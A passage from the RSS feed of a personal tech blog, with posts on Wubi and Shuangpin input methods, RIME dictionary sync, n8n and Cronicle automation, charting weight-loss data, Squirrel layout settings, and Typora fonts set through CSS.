+<p>Thinking about it, I have not used Wubi for 8 years, which seems a bit of a pity. I started tinkering with Wubi input again, first using Wubi as a reverse lookup. I first wanted to find a Simplified Chinese Wubi single-character code table. Someone recommended <a href="https://github.com/aardio/wubi-lex" target="_blank" rel="noopener noreffer ">WubiLex</a>, which is quite useful and comes with a large Wubi dictionary. I started with Microsoft Wubi&rsquo;s single characters, then found many characters were not supported, such as 羴. Since it was going to be a reverse-lookup dictionary, the dictionary had to be complete. Later I used WubiLex&rsquo;s built-in Wubi single-character table, which looks fairly complete. Now Wubi can be used to reverse-lookup characters I do not recognize, and I can also switch over and type with it when I miss it. I thought Wubi typing was carved into my bones, but I have actually forgotten the rule for the last stroke a bit. Time really does make people forget.</p>
+<h2 id="talking-about-shuangpin-again">Talking about Shuangpin again</h2>
+<p>While researching Wubi, I also looked at other shape-based input methods. The one many people currently recommend is Flypy (Xiaohe Yin-Xing), but I am no longer very interested in new shape-based input. During the process I saw someone say, &ldquo;Shuangpin is the input method with the highest return on investment. A few hours is enough to get familiar, a few days is enough to catch up to your original pinyin speed, and it benefits you for a lifetime.&rdquo; In theory, Shuangpin can significantly reduce keystrokes and input error rates. Should I spend time learning Shuangpin? I recommend this article: <a href="https://sspai.com/post/42667" target="_blank" rel="noopener noreffer ">Making Shuangpin no longer an input method only for a few people</a>.</p>
+<p>There are many Shuangpin schemes. The main difference is whether they use the <code>;</code> key. Sogou and Microsoft Shuangpin use <code>;</code> to input <code>ing</code>, while Ziranma and Xiaohe do not use <code>;</code>. I prefer the latter. Xiaohe made some improvements on top of Ziranma, even though many of those improvements involve the author&rsquo;s own factors. I spent about ten minutes on typing practice and found I remembered nothing, but I downloaded a key-layout image and put it on the desktop, and I will still try later. I also recommend this <a href="https://api.ihint.me/shuang/" target="_blank" rel="noopener noreffer ">online Shuangpin practice</a> site, which provides online practice for various Shuangpin schemes, plus a mini program.</p>
+<p><figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/182267.webp" title="image-20240702224244991" >
+        
+    </a><figcaption class="image-caption">Online Shuangpin practice</figcaption>
+    </figure></p>
+<p>I also found a <a href="https://macroxue.github.io/shuangpin/eval.html" target="_blank" rel="noopener noreffer ">Shuangpin scheme evaluation</a> tool. It estimates typing time based on the fingers, positions, and process of keystrokes, scores the scheme, and provides optimization suggestions. In theory, we could design the most efficient Shuangpin input method from the data. <figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2026/12/28/ac2f2a.webp" title="image-20240702225206097" >
+        
+    </a><figcaption class="image-caption">Shuangpin scheme evaluation tool</figcaption>
+    </figure></p>
+<p>After comparing different Shuangpin schemes, I found that the differences among mainstream schemes are not large, from 114.9 to 123.6, less than 10%. Looking at the data simply, compared with full pinyin there is probably about a 20%–30% speed gain. But &ldquo;Flying Cat&rdquo; and &ldquo;Shuffled optimization&rdquo; are far ahead in score. Why is that?</p>
+<table>
+  <thead>
+      <tr>
+          <th>Shuangpin scheme</th>
+          <th>Score</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>Pinyin Jiajia</td>
+          <td>123.6</td>
+      </tr>
+      <tr>
+          <td>National Standard Shuangpin</td>
+          <td>119.9</td>
+      </tr>
+      <tr>
+          <td>Xiaohe Shuangpin</td>
+          <td>118.8</td>
+      </tr>
+      <tr>
+          <td>Microsoft</td>
+          <td>117.9</td>
+      </tr>
+      <tr>
+          <td>Ziranma</td>
+          <td>116.6</td>
+      </tr>
+      <tr>
+          <td>Unispim</td>
+          <td>126.5</td>
+      </tr>
+      <tr>
+          <td>Intelligent ABC</td>
+          <td>114.9</td>
+      </tr>
+      <tr>
+          <td>Daniu</td>
+          <td>131</td>
+      </tr>
+      <tr>
+          <td>Flying Cat</td>
+          <td>174.5</td>
+      </tr>
+      <tr>
+          <td>Full pinyin</td>
+          <td>93.3</td>
+      </tr>
+      <tr>
+          <td>Shuffled optimization</td>
+          <td>182.2</td>
+      </tr>
+  </tbody>
+</table>
+<p>Let&rsquo;s first look at the key-layout images for &ldquo;Flying Cat&rdquo; and &ldquo;Shuffled optimization.&rdquo; Can you see the obvious difference from other Shuangpin input methods? Their initials are shuffled, so you not only need to remember the finals, you also have to relearn the initials. With that, input speed can rise another 30% over other Shuangpin methods. &ldquo;Flying Cat&rdquo; also has another feature: some pinyin can be entered with multiple keys, the so-called &ldquo;flying keys.&rdquo; For example, <code>sh</code> can be entered with either <code>N</code> or <code>A</code>; you use whichever finger is more convenient, a bit like pressing <code>Shift</code>. If you type a letter with your left hand, you press the right <code>Shift</code> with your right hand, and vice versa. I estimate quite a few people do not follow this basic typing convention. Personally I still follow it most of the time.</p>
+<p><figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2024/07/02/72561e.png" title="image-20240702230905969" >
+        
+    </a><figcaption class="image-caption">Flying Cat key layout</figcaption>
+    </figure></p>
+<p><figure><a href="https://pic-1251468582.file.myqcloud.com/pic/2024/07/02/cd486b.png" title="image-20240702230921266" >
+        
+    </a><figcaption class="image-caption">Shuffled optimization key layout</figcaption>
+    </figure></p>
+<p>There is very little material about &ldquo;Flying Cat&rdquo; online. <a href="https://tieba.baidu.com/p/4676554242?pn=1" target="_blank" rel="noopener noreffer ">This post</a> is the original the author published in 2016. The keys really were computed by a program, but there has been little new content since. There is no other material on GitHub either, only <a href="https://github.com/zebats/flying-cat-rime?tab=readme-ov-file" target="_blank" rel="noopener noreffer ">this one</a> that describes Flying Cat configuration in Rime. Below are screenshots from the author&rsquo;s article.</p>
+<p></p>
+<p></p>
+<p></p>
+<h2 id="multi-device-data-sync">Multi-device data sync</h2>
+<p>The data we need to sync can be divided into several kinds:</p>
+<ol>
+<li>Configuration yaml files;</li>
+<li>Dictionary yaml files;</li>
+<li>User input dictionaries, saved in userdb format;</li>
+</ol>
+<p>Let&rsquo;s first look at the sync approach for the first two kinds. The source of this data is maintained in a Git repository.</p>
+<div class="mermaid" id="id-1"></div><p>Now look at the sync approach for user dictionaries. The source of this data is the local data on each input device. After a sync, each device writes its own data to a specified directory on the Weiyun sync drive, and also reads other devices&rsquo; user dictionaries and merges them.</p>
+<div class="mermaid" id="id-2"></div><p>The related script operations on Mac and Windows are maintained in uTools&rsquo; shortcut command plugin, with scheduled execution enabled. On the phone, they run on a schedule through iPhone Shortcuts. The source dictionaries are updated on a schedule through GitHub Workflow, so the whole flow no longer needs manual intervention.</p>]]></description></item><item><title>From Cronicle to n8n: Practicing Automated Workflows</title><link>https://plutotree.me/en/2024/06/from-cronicle-to-n8n-as-workflow-solution/</link><pubDate>Sun, 16 Jun 2024 01:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2024/06/from-cronicle-to-n8n-as-workflow-solution/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2025/04/09/Zqor7I.jpg" referrerpolicy="no-referrer">
+            </div><p>I recently started tinkering with my servers again, focusing on a few unsatisfactory parts of the data update flow:</p>
+<ol>
+<li>Git repository sync: the Guangzhou and Hong Kong servers run git pull every minute via crontab;</li>
+<li>Blog sync: a crontab job on the server runs git fetch, compares the diff, and then triggers the build;</li>
+<li>Cronicle deployment: the Guangzhou server had no Cronicle, so scheduled scripts depended on crontab and execution status could not be viewed in a page.</li>
+</ol>
+<h3 id="deploying-cronicle">Deploying Cronicle</h3>
+<p>To simplify scheduled-job management on the Guangzhou server, I deployed <a href="https://cronicle.net/" target="_blank" rel="noopener noreffer ">Cronicle</a>. There were quite a few steps, but thanks to earlier experience I finished in about ten minutes:</p>
+<ol>
+<li>Apply for and configure a domain, and set up CNAME forwarding;</li>
+<li>Configure Nginx and apply for an HTTPS certificate;</li>
+<li>Install Cronicle (without Docker, directly via a curl command);</li>
+<li>Edit the config file, following the Hong Kong server;</li>
+<li>Start Cronicle;</li>
+<li>Configure jobs on the page, such as process monitoring scripts;</li>
+</ol>
+<p>During deployment I found that Cronicle supports remote access via API, which is exactly the feature I had been hoping for. Deploying an agent on the machine to forward commands has security risks, and a custom configuration page would need extra maintenance, so Cronicle&rsquo;s API met my needs well.</p>
+<h3 id="deploying-n8n">Deploying n8n</h3>
+<p>With Cronicle&rsquo;s API, we have the basis for triggering sync updates from a GitHub push webhook. Next, we need a suitable service to receive webhook requests and call our API endpoints cleanly. At that point I thought of continuous integration (CI). I had tried services such as Jijianyun, but they usually charge per execution and are not cheap. After some searching, I found that <a href="https://n8n.io/" target="_blank" rel="noopener noreffer ">n8n</a> is recommended by many people. Its plugin ecosystem is solid, and it can integrate mainstream services conveniently.</p>
+<p>Deploying n8n is relatively simple:</p>
+<ol>
+<li>Apply for a domain and configure CNAME forwarding;</li>
+<li>Configure Nginx and apply for an HTTPS certificate;</li>
+<li>Deploy n8n with Docker;</li>
+</ol>
+<h3 id="syncing-git-repositories-with-n8n">Syncing git repositories with n8n</h3>
+<p>Configuring the pipeline took some time. I could not find a direct example to follow, so I had to explore step by step.</p>
+<p>Step 1: Add a <code>GitHub Trigger</code> node. After configuring the token, I only saw a <code>Test step</code> button. After clicking it, n8n can automatically configure GitHub&rsquo;s Webhook settings. n8n distinguishes test and production webhook URLs. Note that the production URL still needs to be configured manually on the GitHub page.</p>
+<p>Step 2: Add an <code>HTTP request</code> node to call Cronicle&rsquo;s API.</p>
+<p>A simple test showed the flow could run, but this pipeline did not parse the API response. So the third step is to add a <code>Code</code> node, check the error code, and throw an exception when it is not 0.</p>
+<div class="code-block code-line-numbers open" style="counter-reset: code-block 0">
+    <div class="code-header language-javascript">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-javascript" data-lang="javascript"><span class="line"><span class="cl"><span class="nx">code</span><span class="o">=</span><span class="nx">$input</span><span class="p">.</span><span class="nx">item</span><span class="p">.</span><span class="nx">json</span><span class="p">.</span><span class="nx">code</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">if</span> <span class="p">(</span><span class="nx">code</span> <span class="o">!==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">  <span class="k">throw</span> <span class="k">new</span> <span class="nb">Error</span><span class="p">(</span><span class="sb">`HTTP request failed with code </span><span class="si">${</span><span class="nx">code</span><span class="si">}</span><span class="sb">`</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">return</span> <span class="nx">$input</span><span class="p">.</span><span class="nx">item</span><span class="p">;</span></span></span></code></pre></div></div>
+<p>The overall pipeline configuration contains only three kinds of nodes:</p>
+<p></p>
+<h3 id="syncing-the-blog">Syncing the blog</h3>
+<p>With the git repository sync experience, solving blog sync is actually fairly simple. One side note: n8n&rsquo;s notifications are not elegant. There is no place to configure success and failure messages uniformly. For now, each pipeline needs to be configured separately.</p>
+<p></p>
+<p>I will move more jobs onto n8n later. This is only a start.</p>]]></description></item><item><title>Visualizing Weight-Loss Data</title><link>https://plutotree.me/en/2024/06/lose-weight-data-visualization/</link><pubDate>Sun, 16 Jun 2024 00:31:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2024/06/lose-weight-data-visualization/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2025/04/09/j8rOLc.jpg" referrerpolicy="no-referrer">
+            </div><p>Recently I started a weight-loss journey and made a small bit of progress over the past month. The important part here is not the weight loss itself, but that I needed a way to show my progress clearly. What I mainly wanted was a line chart of weight data. Most health-tracking apps on the market did not seem to meet my needs. Their chart features lacked flexibility in time selection — most apps only support line charts in calendar days, weeks, or months, while what I actually needed was the data change over a range from the start of my weight loss until now.</p>
+<p>I decided to make the charts myself. Among many chart libraries, ECharts stood out for being attractive and powerful. After some experimentation, I found it could meet almost all of my needs.</p>
+<p>I had imagined being able to read my iPhone health data directly on a web page, but Apple&rsquo;s HealthKit does not seem to be open to the web, so I had to take another route. I chose to export all health data from the phone, process it on the computer, and then export it into a format convenient for the web.</p>
+<p>At first I maintained the data as HTML in a git repository. Whenever there was an update, a GitHub workflow would trigger automatically and deploy the update. This approach basically met my needs.</p>
+<p>Then I thought putting data in HTML was not a great solution, so I tried separating the data from the HTML and storing it as JSON instead. That way, whenever I needed to update the data, I only had to change the JSON file and did not need to touch the HTML. This did not actually simplify my work, but it sounds more reasonable, doesn&rsquo;t it?</p>
+<p>I quickly realized that even JSON still needs to be committed through git, which was not the elegant solution I was after. I wanted to edit the data directly on a web page, so I started exploring different options. In the end I found a perfect solution — <a href="https://wujicode.cn" target="_blank" rel="noopener noreffer ">Wuji</a>. It not only provides a visual spreadsheet editing interface, but also an API for fetching data, and it is completely free. Although I am still unclear about possible usage limits, it already met my needs well.</p>
+<p>During deployment I ran into a tricky problem: Wuji&rsquo;s API has a cross-origin access issue. To solve it, I had to set up an nginx server as a relay. That added some complexity, but it finally ensured the data could be transferred and displayed smoothly.</p>
+<p>This was purely a tinkering journey, but fortunately both the GitHub pipeline update flow and the Nginx server were already in place, so the workload was not large. In the end, here is my trend chart. I will not post the URL for now.</p>
+<p></p>]]></description></item><item><title>Squirrel Candidate Layout After the Horizontal Option Change</title><link>https://plutotree.me/en/2024/06/squirrel-skin-horizonetal-conf/</link><pubDate>Thu, 13 Jun 2024 00:30:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2024/06/squirrel-skin-horizonetal-conf/</guid><description><![CDATA[<p>After a recent Squirrel upgrade, the candidate list became vertical. I had not changed any local settings, so the new version likely dropped compatibility with <code>style/horizontal</code>. The release notes confirmed that. This note records how the two layout options look in different combinations. In most cases, setting <code>candidate_list_layout: linear</code> is enough.</p>
+<ul>
+<li>candidate_list_layout: linear</li>
+<li>text_orientation: vertical</li>
+</ul>
+<p></p>
+<ul>
+<li>candidate_list_layout: linear</li>
+<li>text_orientation: horizontal</li>
+</ul>
+<p></p>
+<ul>
+<li>candidate_list_layout: stacked</li>
+<li>text_orientation: horizontal</li>
+</ul>
+<p></p>
+<ul>
+<li>candidate_list_layout: stacked</li>
+<li>text_orientation: vertical</li>
+</ul>
+<p></p>
+]]></description></item><item><title>Notes on My RIME Dictionaries</title><link>https://plutotree.me/en/2024/01/my-rime-dict/</link><pubDate>Tue, 23 Jan 2024 18:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2024/01/my-rime-dict/</guid><description><![CDATA[<div class="featured-image">
+                <img src="https://pic-1251468582.file.myqcloud.com/pic/2025/04/11/BfbxR8.jpg" referrerpolicy="no-referrer">
+            </div><p>The basic dictionaries I first used came from <a href="https://github.com/ssnhd/rime" target="_blank" rel="noopener noreffer ">ssnhd/rime</a>. Here is its dictionary introduction:</p>
+<p></p>
+<p>I mainly used these dictionaries:</p>
+<ul>
+<li><code>luna_pinyin.dict.yaml</code>: the default character table, with some words, 70,000 entries in total;</li>
+<li><code>luna_pinyin.sogou.dict.yaml</code>: sourced from a Sogou dictionary, 1.05 million entries in total;</li>
+<li><code>easy_en.dict.yaml</code>: an English dictionary, 110,000 entries in total;</li>
+</ul>
+<p>I also used several dictionaries I maintain myself:</p>
+<ul>
+<li>A stock name list: I pull A-share stock names with the <a href="https://tushare.pro/" target="_blank" rel="noopener noreffer ">Tushare</a> API and generate a dictionary, 5,000 entries in total;</li>
+<li>My Sogou custom dictionary, exported from Sogou and then manually pruned, 3,000 entries in total;</li>
+<li>A dictionary I maintain by hand, 100 entries in total;</li>
+</ul>
+<p>This set of dictionaries had several problems:</p>
+<ol>
+<li>The dictionaries lacked ongoing updates and maintenance;</li>
+<li>This million-entry Sogou dictionary was of low quality and was not Sogou&rsquo;s built-in dictionary;</li>
+<li>It was based on Traditional Chinese, even though that matches RIME&rsquo;s approach;</li>
+</ol>
+<p>I recently found two fairly good Simplified Chinese dictionaries: <a href="https://github.com/fkxxyz/rime-cloverpinyin" target="_blank" rel="noopener noreffer ">Clover Pinyin</a> and <a href="https://github.com/iDvel/rime-ice" target="_blank" rel="noopener noreffer ">Rime Ice</a>. Rime Ice has 6K stars, is updated fairly promptly, and provides fairly complete features. Here is a feature demo:</p>
+<p></p>
+<p>The author also clearly states that he will maintain several dictionaries long term:</p>
+<ul>
+<li><code>8105</code> character table.</li>
+<li><code>base</code> base dictionary.</li>
+<li><code>ext</code> extended dictionary, a small dictionary.</li>
+<li><code>tencent</code> extended dictionary, a large dictionary.</li>
+<li>Emoji</li>
+</ul>
+<p>Rime Ice uses a lot of <code>lua</code> scripts to implement features. I am not quoting the whole setup here; I only plan to quote the dictionaries. During deployment, though, I found that Weasel stayed in a loading state. After trying things, I found the problem happened when loading the large Tencent dictionary. Searching <a href="https://github.com/rime/weasel/issues/953" target="_blank" rel="noopener noreffer ">GitHub</a> showed that turning off the <code>use_preset_vocabulary</code> setting solves the problem.</p>
+<p>The external dictionaries I currently use keep four Chinese dictionaries from Rime Ice:</p>
+<ul>
+<li><code>cn_dicts/8105</code>     # Character table</li>
+<li><code>cn_dicts/base</code>     # Base dictionary</li>
+<li><code>cn_dicts/ext</code>      # Extended dictionary</li>
+<li><code>cn_dicts/tencent</code>  # Tencent dictionary</li>
+</ul>]]></description></item><item><title>Changing Fonts in Typora</title><link>https://plutotree.me/en/2024/01/modify-typora-font/</link><pubDate>Mon, 22 Jan 2024 18:00:00 +0800</pubDate><author>PlutoTree</author><guid>https://plutotree.me/en/2024/01/modify-typora-font/</guid><description><![CDATA[<p>I have been using Typora since its early beta versions, and more people now treat it as the best Markdown editor. By default, though, it uses SimSun on Windows, which does not look great. We can switch to a better-looking font. The Chinese punctuation in Microsoft YaHei is what I dislike most, and it is even hard to tell some marks apart. I prefer Source Han Sans.</p>
+<p></p>
+<p>Open the theme folder from Typora&rsquo;s settings page, then create an <code>xx.user.css</code> file (<code>xx</code> is your theme name). For example, if the theme is GitHub, create <code>github.user.css</code> with the following content:</p>
+<div class="code-block code-line-numbers" style="counter-reset: code-block 0">
+    <div class="code-header language-css">
+        <span class="code-title"><i class="arrow fas fa-angle-right fa-fw" aria-hidden="true"></i></span>
+        <span class="ellipses"><i class="fas fa-ellipsis-h fa-fw" aria-hidden="true"></i></span>
+        <span class="copy" title="Copy to clipboard"><i class="far fa-copy fa-fw" aria-hidden="true"></i></span>
+    </div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-css" data-lang="css"><span class="line"><span class="cl"><span class="nt">body</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">font-family</span><span class="p">:</span> <span class="s2">&#34;Source Han Sans SC&#34;</span><span class="p">,</span> <span class="s2">&#34;Microsoft Yahei&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nt">header</span><span class="o">,</span> <span class="p">.</span><span class="nc">context-menu</span><span class="o">,</span> <span class="p">.</span><span class="nc">megamenu-content</span><span class="o">,</span> <span class="nt">footer</span><span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">font-family</span><span class="p">:</span> <span class="s2">&#34;Source Han Sans SC&#34;</span><span class="p">,</span> <span class="s2">&#34;Microsoft Yahei&#34;</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="p">.</span><span class="nc">md-fences</span><span class="o">,</span> <span class="nt">tt</span><span class="o">,</span> <span class="nt">code</span> <span class="p">{</span>
+</span></span><span class="line"><span class="cl">    <span class="k">font-family</span><span class="p">:</span> <span class="n">Consolas</span><span class="p">;</span>
+</span></span><span class="line"><span class="cl"><span class="p">}</span></span></span></code></pre></div></div>
+<p>This changes the body font to Source Han Sans and Microsoft YaHei, and the code font to <code>Consolas</code>. For an introduction to Source Han fonts, see the earlier <a href="/2020-12-04/source-hans-font-intro.html" rel="">article</a>. Restart Typora, or switch to another theme and back, for the change to take effect. I recently installed Windows 11 and switched common apps to dark mode, so Typora now uses the official Night theme.</p>
+<p>One more note: you can get the real <code>font-family</code> name from a font inspection tool. The Windows font settings page shows the Chinese family name, which did not work in my tests.</p>
+]]></description></item></channel></rss>
